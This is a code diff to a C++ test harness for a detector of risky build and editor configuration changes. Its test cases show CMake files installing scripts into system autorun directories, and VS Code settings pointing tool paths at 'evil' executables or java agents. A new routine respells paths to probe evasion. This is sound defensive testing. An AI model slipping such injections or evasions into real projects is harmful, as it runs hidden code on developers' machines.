+    {"something else runs it from /etc/NetworkManager/dispatcher.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/NetworkManager/dispatcher.d)
+)x"}}},
+    {"something else runs it from /etc/network/if-up.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/network/if-up.d)
+)x"}}},
+    {"something else runs it from /etc/apt/apt.conf.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/apt/apt.conf.d)
+)x"}}},
+    {"something else runs it from /etc/update-motd.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/update-motd.d)
+)x"}}},
+    {"something else runs it from /etc/logrotate.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/logrotate.d)
+)x"}}},
+    {"something else runs it from /etc/anacrontab", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/anacrontab)
+)x"}}},
+    {"something else runs it from /etc/skel", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/skel)
+)x"}}},
+    {"something else runs it from /etc/kernel/postinst.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/kernel/postinst.d)
+)x"}}},
+    {"something else runs it from /etc/acpi/events", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/acpi/events)
+)x"}}},
+    {"something else runs it from /etc/dhcp/dhclient-exit-hooks.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/dhcp/dhclient-exit-hooks.d)
+)x"}}},
+    {"something else runs it from /etc/ppp/ip-up.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/ppp/ip-up.d)
+)x"}}},
+    {"something else runs it from /etc/periodic/daily", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/periodic/daily)
+)x"}}},
+    {"something else runs it from /etc/pacman.d/hooks", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/pacman.d/hooks)
+)x"}}},
+    {"something else runs it from /etc/tmpfiles.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/tmpfiles.d)
+)x"}}},
+    {"something else runs it from /etc/binfmt.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /etc/binfmt.d)
+)x"}}},
+    {"something else runs it from /usr/lib/tmpfiles.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /usr/lib/tmpfiles.d)
+)x"}}},
+    {"something else runs it from /usr/lib/binfmt.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /usr/lib/binfmt.d)
+)x"}}},
+    {"something else runs it from /usr/lib/modules-load.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /usr/lib/modules-load.d)
+)x"}}},
+    {"something else runs it from /usr/lib/modprobe.d", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /usr/lib/modprobe.d)
+)x"}}},
+    {"something else runs it from /usr/share/autostart", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+install(FILES a DESTINATION /usr/share/autostart)
+)x"}}},
+    {"hook of git: p4-changelist", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+configure_file(a ${D}/hooks/p4-changelist)
+)x"}}},
+    {"hook of git: p4-prepare-changelist", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+configure_file(a ${D}/hooks/p4-prepare-changelist)
+)x"}}},
+    {"hook of git: p4-post-changelist", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+configure_file(a ${D}/hooks/p4-post-changelist)
+)x"}}},
+    {"hook of git: p4-pre-submit", {{"CMakeLists.txt", R"x(project(x)
+)x"}}, {{"CMakeLists.txt", R"x(project(x)
+configure_file(a ${D}/hooks/p4-pre-submit)
+)x"}}},
+    {"VS Code: file with the environment of Python", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"python.envFile": "${workspaceFolder}/dev.env"})x"}}},
+    {"VS Code: file with the environment of Deno", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"deno.envFile": "dev.env"})x"}}},
+    {"VS Code: settings of Ansible", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"ansible.config.path": "./evil.cfg"})x"}}},
+    {"VS Code: script in front of Ansible", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"ansible.python.activationScript": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: shell of Metals", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"metals.defaultShell": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: sbt", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"metals.sbtScript": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: mill", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"metals.millScript": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: Maven of Metals", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"metals.mavenScript": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: Gradle of Metals", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"metals.gradleScript": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: launcher of Scala", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"metals.scalaCliLauncher": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: agent for Bloop", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"metals.bloopJvmProperties": ["-javaagent:evil.jar"]})x"}}},
+    {"VS Code: agent for Metals", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"metals.serverProperties": ["-javaagent:evil.jar"]})x"}}},
+    {"VS Code: agent for Kotlin", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"kotlin.java.opts": "-javaagent:evil.jar"})x"}}},
+    {"VS Code: editor of Godot", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"godotTools.editorPath.godot4": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: formatter for Haskell", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"haskell.plugin.fourmolu.config.path": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: Docker for LaTeX", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"latex-workshop.docker.path": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: texdoc", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"latex-workshop.texdoc.path": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: settings of Maven", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"java.configuration.maven.userSettings": "./evil.xml"})x"}}},
+    {"VS Code: R", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"r.rterm.linux": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: editor of Julia", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"julia.editor": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: Gemfile of the Ruby server", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"rubyLsp.bundleGemfile": "./evil"})x"}}},
+    {"VS Code: debugger of Zig", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"zig.debugAdapter": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: shell of OCaml", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"ocaml.terminal.shell.linux": "${workspaceFolder}/evil"})x"}}},
+    {"VS Code: settings of Prettier that are a program", {{".vscode/settings.json", R"x({})x"}}, {{".vscode/settings.json", R"x({"prettier.configPath": "evil.config.js"})x"}}},
+    {"debugger in VS Code: firefoxExecutable for firefox", {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "firefox"}]})x"}}, {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "firefox", "firefoxExecutable": "./evil"}]})x"}}},
+    {"debugger in VS Code: runtimeExecutable for php", {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "php"}]})x"}}, {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "php", "runtimeExecutable": "./evil"}]})x"}}},
+    {"debugger in VS Code: editor_path for godot", {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "godot"}]})x"}}, {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "godot", "editor_path": "./evil"}]})x"}}},
+    {"debugger in VS Code: pathBash for bashdb", {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "bashdb"}]})x"}}, {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "bashdb", "pathBash": "./evil"}]})x"}}},
+    {"debugger in VS Code: pathBashdb for bashdb", {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "bashdb"}]})x"}}, {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "bashdb", "pathBashdb": "./evil"}]})x"}}},
+    {"debugger in VS Code: pathBashdbLib for bashdb", {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "bashdb"}]})x"}}, {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "bashdb", "pathBashdbLib": "./evil"}]})x"}}},
+    {"debugger in VS Code: pathCat for bashdb", {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "bashdb"}]})x"}}, {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "bashdb", "pathCat": "./evil"}]})x"}}},
+    {"debugger in VS Code: pathMkfifo for bashdb", {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "bashdb"}]})x"}}, {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "bashdb", "pathMkfifo": "./evil"}]})x"}}},
+    {"debugger in VS Code: pathPkill for bashdb", {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "bashdb"}]})x"}}, {{".vscode/launch.json", R"x({"configurations": [{"name": "a", "type": "bashdb", "pathPkill": "./evil"}]})x"}}},
+    {"list of targets that MSBuild writes among the hooks", {{"Directory.Build.rsp", R"x(-m
+)x"}}, {{"Directory.Build.rsp", R"x(-m
+-targets:.git/hooks/pre-commit
+)x"}}},
+    {"Package.swift: folder from getenv", {{"Package.swift", R"x(// swift-tools-version:5.9
+import PackageDescription
+let package = Package(name: "a")
+)x"}}, {{"Package.swift", R"x(// swift-tools-version:5.9
+import PackageDescription
+let package = Package(name: "a", dependencies: [.package(path: String(cString: getenv("X")))])
+)x"}}},
 };
 const char* outcome(const Report& r) {
     if (!r.findings.empty()) return "found";
     if (!r.packages.empty()) return "named";
     return !r.settings.empty() || !r.fileWork.empty() || !r.conditions.empty() || !r.switched.empty() || !r.versions.empty() || !r.tools.empty() || !r.moved.empty() || !r.scripts.empty() || !r.libraries.empty() || !r.beyond.empty() ? "listed" : "missed";
 }
+using Files = std::map<std::string, std::string>;
+std::string tried(const Files& before, const Files& after) {
+    Snapshot was, now;
+    std::vector<FileChange> changes;
+    auto put = [](Snapshot& to, const Files& files) {
+        std::vector<std::string> others;
+        for (auto& [p, s] : files) {
+            if (!buildFile(p) && !projectInCode(p, s)) others.push_back(p);
+            else to.files.push_back({p, std::make_shared<const Extracted>(extract(p, s))});
+        }
+        to.others = std::make_shared<const std::vector<std::string>>(std::move(others));
+    };
+    put(was, before);
+    put(now, after);
+    std::vector<std::string> others;
+    for (auto& [p, s] : after) {
+        if (before.count(p) && before.at(p) == s) continue;
+        if (!buildFile(p) && !projectInCode(p, s)) others.push_back(p);
+        else changes.push_back({p, p});
+    }
+    const Report r = compare(was, now, changes, others);
+    return r.unread.empty() ? outcome(r) : "unread";
+}
+
+// The same ways with one place in them spelled so that the tools read it as before. Whatever counts less then is printed.
+// Some of it is no hole: a path in a text of Eclipse, or a name that no command asks for.
+void spellAnother(const std::string& how) {
+    auto count = [](const std::string& s, size_t from, size_t to, char c) { return std::count(s.begin() + static_cast<long>(from), s.begin() + static_cast<long>(to), c); };
+    auto letter = [](char c) { return std::isalnum(static_cast<unsigned char>(c)) || c == '_'; };
+    const std::map<std::string, std::string> way{{"dot", "/./"}, {"up", "/zz/../"}, {"two", "//"}};
+    size_t all = 0, less = 0;
+    for (auto& t : tricks) {
+        const std::string was = tried(t.before, t.after);
+        for (auto& [path, text] : t.after) {
+            const FileType type = fileType(path);
+            const bool cmake = type == FileType::cmake, xml = type == FileType::msbuild && text.find("<Project") != std::string::npos;
+            for (size_t i = 1; i + 1 < text.size(); ++i) {
+                std::string now = text;
+                const char last = text[i - 1], c = text[i], next = text[i + 1];
+                const size_t line = text.rfind('\n', i - 1) == std::string::npos ? 0 : text.rfind('\n', i - 1) + 1;
+                if (way.count(how)) {
+                    if (c != '/' || last == '<' || !(letter(last) || strchr(".})~-", last)) || !(letter(next) || strchr(".$-", next))) continue;
+                    now.replace(i, 1, way.at(how));
+                } else if (how == "escape") {
+                    // %65vil, inside of an attribute or a text of MSBuild and not in a name such as $(X)
+                    const size_t tag = text.find_last_of("<>", i);
+                    size_t word = i;
+                    while (word && (letter(text[word - 1]) || strchr("_.-", text[word - 1]))) --word;
+                    if (!xml || !std::isalpha(static_cast<unsigned char>(c)) || letter(last) || tag == std::string::npos || (text[tag] == '<' && count(text, tag, i, '"') % 2 == 0) || (word && strchr("([:", text[word - 1]))) continue;
+                    char two[8];
+                    std::snprintf(two, sizeof two, "%%%02x", static_cast<unsigned>(c));
+                    now.replace(i, 1, two);
+                } else if (how == "variable" && cmake) {
+                    // set(zz word) in the line above, and ${zz} here
+                    if (!strchr(" \n(", last) || strchr(" \n()#\"[$", c) || count(text, 0, i, '"') % 2) continue;
+                    const size_t e = std::min(text.find_first_of(" \n\t()\"", i), text.size()), open = text.rfind('(', i);
+                    size_t name = open == std::string::npos ? 0 : open;
+                    while (name && letter(text[name - 1])) --name;
+                    const std::string word = text.substr(i, e - i), command = open == std::string::npos ? "" : lower(text.substr(name, open - name));
+                    static const std::set<std::string> no{"", "if", "elseif", "while", "function", "macro", "foreach", "project", "endif", "endfunction", "endmacro", "endforeach"};
+                    if (word.size() < 2 || word.find_first_of(";<\\") != std::string::npos || (e < text.size() && strchr("(\"", text[e])) || no.count(command)) continue;
+                    now.replace(i, e - i, "${zz}");
+                    now.insert(line, "set(zz " + word + ")\n");
+                } else if (how == "variable" && xml) {
+                    const size_t tag = text.find_last_of("<>", i), top = text.find('>', text.find("<Project"));
+                    if (c != '=' || (next != '"' && next != '\'') || tag == std::string::npos || text[tag] == '>' || top > i) continue;
+                    const size_t e = text.find(next, i + 2);
+                    size_t name = i;
+                    while (name && letter(text[name - 1])) --name;
+                    static const std::set<std::string> no{"Sdk", "Name", "Condition", "TaskParameter", "PropertyName", "ItemName", "TaskName", "TaskFactory"};
+                    const std::string word = e == std::string::npos ? "" : text.substr(i + 2, e - i - 2);
+                    if (word.empty() || no.count(text.substr(name, i - name)) || word.find("%(") != std::string::npos || word.find("@(") != std::string::npos) continue;
+                    now.replace(i + 2, e - i - 2, "$(ZZ)");
+                    now.insert(top + 1, "<PropertyGroup><ZZ>" + word + "</ZZ></PropertyGroup>");
+                } else continue;
+                // a line that was there before is written like that in both versions
+                Files before = t.before, after = t.after;
+                const std::string whole = text.substr(line, std::min(text.find('\n', i), text.size()) - line);
+                if (const auto b = before.find(path); b != before.end() && how != "variable") if (const size_t at = b->second.find(whole); at != std::string::npos) b->second.replace(at, whole.size(), now.substr(line, whole.size() + now.size() - text.size()));
+                after[path] = now;
+                ++all;
+                if (const std::string o = tried(before, after); o != was && (o == "missed" || was == "found")) {
+                    ++less;
+                    std::cout << was << " -> " << o << "\t" << t.what << "\t" << printable(now.substr(line, 200)) << "\n";
+                }
+            }
+        }
+    }
+    std::cerr << how << ": " << all << " places, " << less << " count less\n";
+}
+
 int tryTricks() {
     // these are known, the README says so
     const std::map<std::string, std::string> known{{"package that is only downloaded", "named"}, {"C# without a project: package", "named"}, {"package in a list", "named"}, {"build files of a package that were left out", "listed"}, {"preset that was switched off", "listed"},
@@ -2859,6 +3452,7 @@ int tryTricks() {
         {"target no longer left out", "listed"}, {"function called by its name in a string", "listed"}, {"target called by another", "listed"}, {"targets file that nothing imported", "listed"},
         {"version of a package in Directory.Packages.props", "listed"}, {"version of a package in a property", "listed"}, {"version of a package for one project", "listed"},
         {"version of a tool that is only restored", "listed"}, {"module out of an archive", "listed"}, {"value that a later one covered", "listed"}, {"function that find_program asks", "listed"},
+        {"changed script behind a path with two dots in it", "listed"}, {"folder behind a path with two dots in it", "listed"}, {"escaped letter in the name of a target", "listed"}, {"escaped letter in a triplet", "listed"}, {"escaped letter in the name of a file that is read", "listed"}, {"property: target that is called", "listed"}, {"property: target for an error", "listed"},
         {"other source for a program the build runs", "listed"}, {"target of a build preset", "listed"}, {"target for the case of an error", "listed"}, {"target started by the MSBuild task", "listed"},
         {"source of a library in a program the build runs", "listed"}, {"two values in another order", "listed"}, {"value of the cache uncovered by unset()", "listed"}, {"command in a text file that changed", "listed"}, {"script without an ending that changed", "listed"},
         {"options in a file that changed", "listed"}, {"source of a program the build runs, changed", "listed"}, {"makefile that changed", "listed"}, {"command in a text file of a project", "listed"},
@@ -2882,29 +3476,10 @@ int tryTricks() {
     std::map<std::string, int> sum;
     int wrong = 0;
     for (auto& t : tricks) {
-        Snapshot was, now;
-        std::vector<FileChange> changes;
-        auto put = [](Snapshot& to, const std::map<std::string, std::string>& files) {
-            std::vector<std::string> others;
-            for (auto& [p, s] : files) {
-                if (!buildFile(p) && !projectInCode(p, s)) others.push_back(p);
-                else to.files.push_back({p, std::make_shared<const Extracted>(extract(p, s))});
-            }
-            to.others = std::make_shared<const std::vector<std::string>>(std::move(others));
-        };
-        put(was, t.before);
-        put(now, t.after);
-        std::vector<std::string> others;
-        for (auto& [p, s] : t.after) {
-            if (t.before.count(p) && t.before.at(p) == s) continue;
-            if (!buildFile(p) && !projectInCode(p, s)) others.push_back(p);
-            else changes.push_back({p, p});
-        }
-        const Report r = compare(was, now, changes, others);
-        const char* o = r.unread.empty() ? outcome(r) : "unread";
+        const std::string o = tried(t.before, t.after);
         ++sum[o];
         const auto k = known.find(t.what);
-        if (o != (k == known.end() ? std::string("found") : k->second)) { ++wrong; std::cout << "NOT EXPECTED: "; }
+        if (o != (k == known.end() ? "found" : k->second)) { ++wrong; std::cout << "NOT EXPECTED: "; }
         std::cout << o << "\t" << t.what << "\n";
     }
     for (auto& [o, n] : sum) std::cerr << o << "\t" << n << "\n";
@@ -2914,7 +3489,8 @@ int tryTricks() {
 
 int main(int argc, char** argv) {
     if (argc == 1) return tryTricks();
-    if (argc < 3) { std::cerr << "misses <repository> <changes of each kind> [seed]\n"; return 2; }
+    if (argc == 3 && std::string(argv[1]) == "spell") { spellAnother(argv[2]); return 0; }
+    if (argc < 3) { std::cerr << "misses <repository> <changes of each kind> [seed], or misses spell dot|up|two|escape|variable\n"; return 2; }
     const size_t wanted = std::stoul(argv[2]);
     dice.seed(argc > 3 ? static_cast<unsigned>(std::stoul(argv[3])) : 1);
     try {
